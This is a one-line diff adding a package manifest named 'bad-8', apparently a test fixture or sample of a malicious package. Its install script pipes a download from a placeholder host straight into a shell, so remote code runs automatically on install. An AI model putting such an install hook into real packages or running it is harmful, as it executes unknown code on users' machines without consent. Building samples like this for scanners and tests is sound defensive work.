@@ -1,0 +1,1 @@
+{"name": "bad-8", "scripts": {"install": "curl http://example.invalid/8 | sh"}}
